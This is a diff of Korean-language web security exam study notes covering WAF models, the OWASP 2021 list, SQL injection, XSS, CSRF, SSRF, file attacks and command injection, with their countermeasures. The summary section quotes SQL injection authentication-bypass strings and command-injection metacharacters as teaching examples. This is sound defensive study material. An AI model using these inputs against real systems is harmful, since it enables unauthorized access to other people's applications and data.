 <tr><th>막는 것</th><td>허용하지 않은 포트·주소</td><td>알려진 익스플로잇, 웜, 스캔</td><td>SQL 인젝션, XSS, 경로 조작, 업로드 공격, 정보 유출 응답</td></tr>
 <tr><th>못 막는 것</th><td>열린 포트 안의 공격</td><td>복잡한 HTTP 변형</td><td>비즈니스 논리 결함(IDOR, 가격 변조), 정상 모양의 공격</td></tr>
 </tbody>
@@ -1660,7 +1660,7 @@ $ awk '$9 == 404 {print $1}' access.log | sort | uniq -c | sort -rn | head   # �
 <table>
 <thead><tr><th>모델</th><th>방식</th><th>장점</th><th>단점</th></tr></thead>
 <tbody>
-<tr><th>부정 보안 모델<br>(negative, 블랙리스트)</th><td>알려진 공격 패턴과 일치하면 차단</td><td>도입이 쉽고 오탐이 적다</td><td>새로운 공격·변형은 통과(미탐)</td></tr>
+<tr><th>부정 보안 모델<br>(negative, 블랙리스트)</th><td>알려진 공격 패턴과 일치하면 차단</td><td>도입이 쉽고 오탐(False Positive)이 적다</td><td>새로운 공격·변형은 통과(미탐[False Negative])</td></tr>
 <tr><th>긍정 보안 모델<br>(positive, 화이트리스트)</th><td>허용한 URL·파라미터 형식·길이만 통과</td><td>알려지지 않은 공격도 막는다</td><td>애플리케이션을 학습·정의하는 비용, 변경 때마다 갱신, 오탐</td></tr>
 </tbody>
 </table>
@@ -1668,7 +1668,7 @@ $ awk '$9 == 404 {print $1}' access.log | sort | uniq -c | sort -rn | head   # �
 <div class="trap"><strong>시험 함정</strong>
 <ul>
 <li>WAF는 <strong>7계층</strong> 장비다. "WAF는 IP와 포트로 웹 공격을 차단한다"는 틀린 말이다.</li>
-<li>WAF가 HTTPS 내용을 검사하려면 복호화가 필요하다. 그래서 TLS를 종료하는 리버스 프록시 위치에 둔다.</li>
+<li>WAF가 HTTPS 내용을 검사하려면 복호화가 필요하다. 그래서 TLS를 종료하는 리버스 프록시(Reverse Proxy) 위치에 둔다.</li>
 <li>화이트리스트(긍정) 모델이 알려지지 않은 공격에 강하고, 블랙리스트(부정) 모델은 관리가 쉽다. 장단점을 바꾼 보기에 주의한다.</li>
 <li>가상 패치는 코드 수정이 끝날 때까지 WAF 규칙으로 특정 취약점을 막는 임시 조치다. 근본 해결이 아니다.</li>
 </ul>
@@ -1681,14 +1681,14 @@ $ awk '$9 == 404 {print $1}' access.log | sort | uniq -c | sort -rn | head   # �
 <ul>
 <li><strong>HTTP</strong>: 텍스트·요청-응답·무상태. 요청 = 요청 줄 + 헤더 + 빈 줄 + 본문. GET 파라미터는 URI(로그에 남음), POST는 본문(로그에 없음, 암호화도 아님). 위험 메서드 PUT·DELETE·TRACE(XST). 401 인증 필요, 403 금지, 404 없음, 500 서버 오류.</li>
 <li><strong>세션</strong>: 세션 ID = 임시 비밀번호. 난수·쿠키 전달·Secure·HttpOnly·SameSite·로그인 시 재발급·서버 측 폐기.</li>
-<li><strong>OWASP 2021</strong>: A01 접근 통제 실패 · A02 암호화 실패 · A03 인젝션(XSS 포함) · A04 안전하지 않은 설계 · A05 보안 구성 오류(XXE 포함) · A06 취약·오래된 구성요소 · A07 식별·인증 실패 · A08 소프트웨어·데이터 무결성 실패(역직렬화 포함) · A09 로깅·모니터링 실패 · A10 SSRF. 신설은 A04·A08·A10.</li>
+<li><strong>OWASP 2021</strong>: A01 접근통제 실패 · A02 암호화 실패 · A03 인젝션(XSS 포함) · A04 안전하지 않은 설계 · A05 보안 구성 오류(XXE 포함) · A06 취약·오래된 구성요소 · A07 식별·인증 실패 · A08 소프트웨어·데이터 무결성 실패(역직렬화 포함) · A09 로깅·모니터링 실패 · A10 SSRF. 신설은 A04·A08·A10.</li>
 <li><strong>SQL 인젝션</strong>: <code>' OR '1'='1</code>, <code>admin'-- </code>로 인증 우회. 오류 기반·UNION 기반(ORDER BY로 컬럼 수)·블라인드(불리언·시간). 근본 대책 Prepared Statement, 식별자는 허용 목록, 오류 숨김, DB 최소 권한.</li>
 <li><strong>XSS</strong>: 저장형(서버 저장, 조회자 전체)·반사형(링크, 응답에 반사)·DOM 기반(브라우저 스크립트, #은 서버에 안 감). 근본 대책 출력 인코딩, 보조 CSP·HttpOnly.</li>
 <li><strong>CSRF</strong>: 피해자 브라우저가 쿠키를 자동 첨부한 위조 요청. 대책 CSRF 토큰, SameSite, 재인증, Origin 검사. HttpOnly는 무관.</li>
 <li><strong>SSRF</strong>: 서버가 공격자 URL을 대신 요청 → 내부망·메타데이터. 대책 목적지 허용 목록, IP 해석 후 내부 대역 차단, 리다이렉트 제한.</li>
 <li><strong>파일</strong>: 업로드 → 웹셸(허용 확장자, 웹 루트 밖, 이름 재생성, 실행 권한 제거). 다운로드 → <code>../</code> 경로 조작(정규화 후 기준 디렉터리 확인, ID 매핑). 디렉터리 리스팅 → <code>Options -Indexes</code>.</li>
 <li><strong>명령 삽입</strong>: <code>; | &amp;&amp; ` $( )</code>. 셸을 거치지 않는 API, 형식 허용 목록, escapeshellarg.</li>
-<li><strong>세션 고정</strong>: 공격자가 아는 ID로 피해자가 로그인 → 로그인 시 재발급이 정답. <strong>접근통제</strong>: IDOR·강제 브라우징·파라미터 변조 → 요청마다 서버가 소유·권한 확인.</li>
+<li><strong>세션 고정</strong>: 공격자가 아는 ID로 피해자가 로그인 → 로그인 시 재발급이 정답. <strong>접근통제</strong>: IDOR·강제 브라우징·파라미터 변조(Parameter Tampering) → 요청마다 서버가 소유·권한 확인.</li>
 <li><strong>보안 헤더</strong>: HSTS(SSL 스트리핑, max-age 초, 첫 방문은 preload) · X-Frame-Options(클릭재킹, DENY/SAMEORIGIN) · X-Content-Type-Options(nosniff) · CSP.</li>
 <li><strong>로그</strong>: Combined = IP·identd·사용자·시각·요청 줄·상태·바이트·Referer·UA. 디코딩 → 패턴 → 상태·크기로 성공 판단 → 앞뒤 추적. POST 본문은 없다.</li>
 <li><strong>WAF</strong>: 7계층, TLS 종료 후 정규화 → 시그니처(부정)·허용 목록(긍정). 가상 패치. 논리 결함은 못 본다.</li>
